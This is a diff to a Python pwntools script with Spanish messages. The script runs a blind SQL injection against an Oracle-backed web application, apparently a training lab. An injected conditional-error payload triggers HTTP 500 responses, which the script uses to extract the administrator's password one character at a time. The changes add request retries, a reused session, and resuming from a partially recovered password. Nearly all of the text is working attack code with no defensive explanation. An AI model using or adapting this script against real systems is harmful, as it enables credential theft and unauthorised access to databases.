@@ -1,15 +1,17 @@
+
+
+
 #!/usr/bin/env python3
 from pwn import *
 import requests
 import signal
 import sys
 import string
+import time
 import urllib3
 
-# Desactivar advertencias de certificados SSL no verificados
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
-# Manejar Ctrl+C para salir limpiamente
 def def_handler(sig, frame):
     print("\n\n[!] Saliendo...\n")
     sys.exit(1)
@@ -22,14 +24,17 @@ tracking_id = 'r8CCBpxXJBtRguQe'
 characters = string.ascii_lowercase + string.digits
 
 def makeSQLi():
-    password = ''
+    password = 'g8'
     p1 = log.progress("Fuerza bruta SQLi")
-    p1.status("Iniciando ataque Blind SQLi (Conditional Errors)...")
+    p1.status("Reanudando ataque Blind SQLi...")
 
     p2 = log.progress("Password")
+    p2.status(password)
 
-    # Rango de posiciones (1 al 20; amplía si la contraseña es más larga)
-    for position in range(1, 21):
+    session = requests.Session()
+    session.verify = False
+
+    for position in range(3, 21):
         found_char = False
         for char in characters:
             payload = f"'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator' AND SUBSTR(password,{position},1)='{char}')||'"
@@ -39,20 +44,23 @@ def makeSQLi():
 
             p1.status(f"Probando posición {position}: {char}")
 
-            try:
-                r = requests.get(url, cookies=cookies, verify=False, timeout=10)
-            except requests.RequestException as e:
-                log.failure(f"Error de conexión: {e}")
+            for intento in range(5):
+                try:
+                    r = session.get(url, cookies=cookies, timeout=30)
+                    break
+                except requests.RequestException:
+                    p1.status(f"Retraso en pos {position} ({char}), reintento {intento + 1}/5...")
+                    time.sleep(2)
+            else:
+                log.failure("El servidor dejó de responder (verifica si la sesión sigue activa).")
                 sys.exit(1)
 
-            # En Oracle, TO_CHAR(1/0) provoca un HTTP 500 cuando el carácter coincide
             if r.status_code == 500:
                 password += char
                 p2.status(password)
                 found_char = True
                 break
 
-        # Si recorrió todos los caracteres y no encontró ninguno, ya terminó la contraseña
         if not found_char:
             break
 
